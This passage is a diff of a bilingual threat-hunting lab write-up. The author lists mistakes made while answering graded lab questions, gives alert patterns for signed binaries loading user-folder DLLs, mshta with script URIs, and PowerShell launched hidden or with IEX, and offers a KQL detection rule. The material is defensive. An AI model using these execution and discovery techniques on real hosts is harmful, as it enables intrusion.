-    <div><b><span class="en">Port 80 is not a non-web port</span><span class="es">El puerto 80 no es un puerto no web</span></b><p class="en">The first outside IP I found looked like the answer until I read the port column. It was a web beacon. Filtering ports out in the query would have saved the detour.</p><p class="es">La primera IP externa que encontré parecía la respuesta hasta que leí la columna del puerto. Era un beacon web. Filtrar los puertos en la consulta me habría ahorrado el desvío.</p></div>
+    <div><b><span class="en">The clean-up looked like the attack</span><span class="es">La limpieza parecía el ataque</span></b><p class="en">I first gave <code>cmd.exe</code> as the binary that ran the DLL. It only deleted it. "Runs a DLL" meant the process that had the DLL as something to execute, not something to remove.</p><p class="es">Primero di <code>cmd.exe</code> como el binario que ejecutó la DLL. Solo la borraba. "Runs a DLL" se refería al proceso que tenía la DLL como algo que ejecutar, no como algo que borrar.</p></div>
+    <div><b><span class="en">A parent from the wrong day</span><span class="es">Un padre del día equivocado</span></b><p class="en">The PowerShell I traced back to <code>explorer.exe</code> ran the morning after the DLL. When a question says "after X", I now start from X's timestamp instead of the first match I find.</p><p class="es">El PowerShell que rastreé hasta <code>explorer.exe</code> corrió la mañana siguiente a la DLL. Cuando una pregunta dice "después de X", ahora parto de la hora de X y no de la primera coincidencia.</p></div>
+    <div><b><span class="en">I guessed the wrong URI scheme</span><span class="es">Adiviné mal el esquema URI</span></b><p class="en">I expected <code>javascript:</code>, the scheme seen most often with mshta. The command line said <code>about:</code>. Read the evidence before answering from memory.</p><p class="es">Esperaba <code>javascript:</code>, el esquema que más se ve con mshta. La línea de comandos decía <code>about:</code>. Leer la evidencia antes de responder de memoria.</p></div>
+    <div><b><span class="en">Port 80 is not a non-web port</span><span class="es">El puerto 80 no es un puerto no web</span></b><p class="en">The first outside IP I found looked like the answer until I read the port column: it was the loader's web C2. Filtering ports in the query would have saved the detour.</p><p class="es">La primera IP externa que encontré parecía la respuesta hasta que leí la columna del puerto: era el C2 web del loader. Filtrar los puertos en la consulta me habría ahorrado el desvío.</p></div>
     <div><b><span class="en">The query engine only takes part of KQL</span><span class="es">El motor solo acepta parte de KQL</span></b><p class="en">It refused <code>search</code> without a table, <code>getschema</code> and verbatim <code>@"..."</code> strings, returned a 503 on an unbounded query and a semantic error on a time filter. I also looked for Sysmon event codes in the EDR table, where that column doesn't exist. Every query now starts from one named table, uses ordinary escaped strings and ends with <code>take</code>.</p><p class="es">Rechazó <code>search</code> sin tabla, <code>getschema</code> y los strings verbatim <code>@"..."</code>, devolvió un 503 con una consulta sin acotar y un error semántico con un filtro de tiempo. Además busqué códigos de evento de Sysmon en la tabla del EDR, donde esa columna no existe. Ahora cada consulta empieza por una tabla con nombre, usa strings normales escapados y termina con <code>take</code>.</p></div>
-    <div><b><span class="en">Right answer, wrong format</span><span class="es">Respuesta correcta, formato equivocado</span></b><p class="en">Spaces around the <code>|</code>, an <code>s</code> left over from the <code>/s</code> switch, or a whole command line where two parts were asked for were each enough to fail an answer.</p><p class="es">Espacios alrededor del <code>|</code>, una <code>s</code> que quedó del switch <code>/s</code>, o una línea de comandos entera donde se pedían dos partes bastaron cada uno para que fallara una respuesta.</p></div>
+    <div><b><span class="en">Right answer, wrong format</span><span class="es">Respuesta correcta, formato equivocado</span></b><p class="en">Spaces around a <code>|</code>, an <code>s</code> left over from the <code>/s</code> switch, or a whole command line where two parts were asked for were each enough to fail.</p><p class="es">Espacios alrededor de un <code>|</code>, una <code>s</code> que quedó del switch <code>/s</code>, o una línea de comandos entera donde se pedían dos partes bastaron cada uno para fallar.</p></div>
    </div>
   </section>
 
@@ -625,11 +704,11 @@ sysmon_logs
     <div><b><span class="en">A signed binary loading a DLL from a user folder</span><span class="es">Un binario firmado cargando una DLL de una carpeta de usuario</span></b><p class="en"><code>regsvr32</code> or <code>rundll32</code> with a <code>.dll</code> under <code>Downloads</code>, <code>Desktop</code>, <code>AppData</code> or <code>Public</code>.</p><p class="es"><code>regsvr32</code> o <code>rundll32</code> con una <code>.dll</code> bajo <code>Downloads</code>, <code>Desktop</code>, <code>AppData</code> o <code>Public</code>.</p></div>
     <div><b><span class="en">mshta with a URI instead of a file</span><span class="es">mshta con un URI en vez de un archivo</span></b><p class="en"><code>about:</code>, <code>javascript:</code> or <code>vbscript:</code> in its command line. mshta has almost no legitimate use in an office.</p><p class="es"><code>about:</code>, <code>javascript:</code> o <code>vbscript:</code> en su línea de comandos. mshta casi no tiene uso legítimo en una oficina.</p></div>
     <div><b><span class="en">A script host starting PowerShell</span><span class="es">Un script host lanzando PowerShell</span></b><p class="en"><code>mshta</code>, <code>wscript</code> or <code>cscript</code> as the parent of <code>powershell.exe</code>, worse with <code>-w hidden</code> or <code>IEX</code>.</p><p class="es"><code>mshta</code>, <code>wscript</code> o <code>cscript</code> como padre de <code>powershell.exe</code>, peor si lleva <code>-w hidden</code> o <code>IEX</code>.</p></div>
-    <div><b><span class="en">A discovery burst</span><span class="es">Una ráfaga de reconocimiento</span></b><p class="en"><code>nltest</code>, <code>whoami /all</code> and <code>systeminfo</code> from one parent within minutes.</p><p class="es"><code>nltest</code>, <code>whoami /all</code> y <code>systeminfo</code> desde un mismo padre en pocos minutos.</p></div>
+    <div><b><span class="en">A discovery burst, then a rhythm</span><span class="es">Una ráfaga de reconocimiento y luego un ritmo</span></b><p class="en"><code>nltest</code>, <code>whoami /all</code> and <code>systeminfo</code> from one parent within minutes, and the same URL path to one destination at fixed intervals.</p><p class="es"><code>nltest</code>, <code>whoami /all</code> y <code>systeminfo</code> desde un mismo padre en pocos minutos, y la misma ruta hacia un destino a intervalos fijos.</p></div>
    </div>
-   <p class="en">The rule I wrote for the first and third alerts, in a form the lab's engine accepted. In production it should join both halves by host inside a time window, so it fires only when they happen in order.</p>
+   <p class="en">The rule I wrote for the first and third alerts, in the form the lab's engine accepted. In production it should join both halves by host inside a time window, so it fires only when they happen in order.</p>
    <p class="es">La regla que escribí para la primera y la tercera alerta, en la forma que aceptó el motor del lab. En producción debería unir las dos mitades por host dentro de una ventana de tiempo, para que solo salte cuando ocurren en orden.</p>
-   <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>edr_process
+   <div class="code"><button type="button"><span class="en">Copy</span><span class="es">Copiar</span></button><pre>logs_edr_CL
 | where (process_name in~ ("regsvr32.exe", "rundll32.exe")
         and process_command_line contains "\\Users\\"
         and process_command_line contains ".dll")
@@ -640,8 +719,8 @@ sysmon_logs
 | take 100</pre></div>
   </section>
 
-  <p class="note en">The lab's name, its questions, answers and indicators are left out on purpose, and table names are generic: these notes are about method.</p>
-  <p class="note es">El nombre del lab, sus preguntas, respuestas e indicadores quedan fuera a propósito, y los nombres de tablas son genéricos: estas notas son sobre el método.</p>
+  <p class="note en">Indicators are defanged and come from a training lab. The lab's name and its question-and-answer key are left out; the findings are mine.</p>
+  <p class="note es">Los indicadores están neutralizados y salen de un laboratorio de práctica. El nombre del lab y su clave de preguntas y respuestas quedan fuera; los hallazgos son míos.</p>
   <nav class="next" aria-label="More lab notes"><a href="#labs"><span class="en">All lab notes</span><span class="es">Todas las notas</span></a><a href="#lab-macro-to-cloud-intrusion"><span class="en">Next: macro to cloud intrusion</span><span class="es">Siguiente: de una macro a la nube</span></a></nav>
  </div>
 </main>
